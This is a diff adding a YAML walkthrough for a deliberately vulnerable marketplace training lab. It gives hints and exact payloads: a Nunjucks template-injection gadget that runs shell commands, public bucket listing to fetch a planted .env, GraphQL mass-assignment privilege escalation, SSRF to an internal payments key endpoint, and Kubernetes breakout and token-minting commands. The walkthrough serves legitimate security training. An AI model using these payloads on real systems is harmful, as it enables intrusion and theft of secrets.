@@ -1,0 +1,51 @@
+apiVersion: vulnlab.dev/v1
+kind: Walkthrough
+labId: bazaar-market
+objectives:
+  - id: foothold-a
+    hints:
+      - "Sellers can set a custom theme for their storefront page. How is that theme actually turned into HTML? Templating engines sometimes evaluate expressions inside the text you give them, not just substitute values."
+      - "Try sending a template that contains a simple arithmetic expression and see if it gets calculated."
+    steps:
+      - text: "Set a store's theme: `POST /seller/<store>/theme` with body `{\"template\":\"{{7*7}}\"}`."
+      - text: "View the store page: `GET /store/<store>`. If it shows `49` instead of the literal text `{{7*7}}`, the theme is being rendered as a real template, not just displayed: Server-Side Template Injection."
+      - text: "Escalate that to code execution with a Nunjucks gadget. Set the theme to: `{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('id').toString()\")()}}`"
+      - text: "Viewing the store page now runs `id` inside the storefront container and prints the result, confirmed to run as root."
+
+  - id: foothold-b
+    hints:
+      - "There's an asset storage bucket for the marketplace. Buckets are sometimes misconfigured to allow public listing. Try browsing it directly with no credentials."
+    steps:
+      - text: "Browse the assets service directly: `GET http://<host>:<assets-port>/bazaar-assets/`. If you can list its contents with no login, the bucket is public."
+      - text: "Look inside a `ci/` folder in that bucket. On the Docker version of this lab, a `ci/.env` file is planted there: `GET .../bazaar-assets/ci/.env`."
+      - text: "That file contains a flag and points at an internal Docker registry with no authentication, a secondary pivot if you want to push a poisoned image."
+      - text: "Note for this lab's Docker substrate specifically: the original Kubernetes version of this lab also leaks a working kubeconfig here, which is how Path B reaches the crown jewel and cluster-admin on a real cluster. Without a cluster underneath, that file has nothing to connect to, so on vulnlab's current Docker mode this path proves the bucket misconfiguration and stops there."
+
+  - id: foothold-c
+    hints:
+      - "The vendor API is a GraphQL endpoint. Is introspection turned on? If so, you can ask the API to describe its entire schema to you, including anything not meant to be public."
+      - "Once you're logged in, look at the mutation that lets you update your own profile. What happens if you include fields in your update that you shouldn't be able to set?"
+    steps:
+      - text: "Query the schema: `POST /graphql` with `{\"query\":\"{__schema{types{name fields{name}}}}\"}`. Introspection is enabled, so you can see every type and field, including an admin-only `diagnostics` resolver."
+      - text: "Register and log in: `mutation{register(email:\"x@y.z\",password:\"p\")}` then `mutation{login(email:\"x@y.z\",password:\"p\")}`. The login response is a token; send it back as the `x-token` header on later requests."
+      - text: "Call `updateProfile` with a patch that sets fields you were never given a form for: `mutation{updateProfile(patch:\"{\\\"isPlatformAdmin\\\":true}\"){isPlatformAdmin}}`. The resolver merges your patch onto your own user record with no field allow-list, so you just made yourself a platform admin."
+      - text: "Now call the admin-only resolver you found in the schema: `{diagnostics(url:\"http://payments:7000/internal/keys\")}`. It does a server-side fetch of any URL you give it and returns the body, SSRF into the `payments` service, which has no public port of its own."
+      - text: "The response is the live payments key. That's both this objective and the crown jewel at once."
+
+  - id: crown-jewel
+    hints:
+      - "Any one of the three paths above gets you here eventually. The prize is a live-looking Stripe key."
+    steps:
+      - text: "Path C reaches it directly, via the `diagnostics` SSRF resolver calling `http://payments:7000/internal/keys`."
+      - text: "Path A reaches it by using the RCE in the storefront pod to read the payments Secret the `storefront-sa` ServiceAccount can access, which needs a real Kubernetes cluster underneath (see the `cluster-admin` objective)."
+      - text: "Path B, on a real Kubernetes cluster, reaches it using the leaked kubeconfig to read the Secret directly with `kubectl get secrets`. On vulnlab's Docker substrate there is no cluster, so Path B alone does not reach this objective there; use Path A or C instead."
+      - text: "Submit the `sk_live_...` value you recovered as the flag."
+
+  - id: cluster-admin
+    hints:
+      - "This objective needs a real Kubernetes cluster underneath the lab, which vulnlab's local Docker mode doesn't provide yet. It documents the intended path for when that substrate exists."
+    steps:
+      - text: "From Path A: the storefront pod's RCE runs as root under `storefront-sa`, which can `create pods` and `pods/exec`. Schedule a privileged or hostPath-mounting pod from there to break out to the node."
+      - text: "From Path B: the leaked kubeconfig is bound to `pathb-sa`, which has cluster-wide `secrets` read and `serviceaccounts/token create`. Use `kubectl create token <a-more-privileged-sa>` to mint yourself a stronger token directly."
+      - text: "Path C is SSRF-only and never yields a shell or a token, so it cannot reach this objective by itself. That's intentional: completion only requires one foothold plus the crown jewel."
+      - text: "Proof of completion is a write a landing ServiceAccount cannot do: `kubectl create configmap bazaar-pwned -n kube-system --from-literal=session=<SESSION_ID>`."
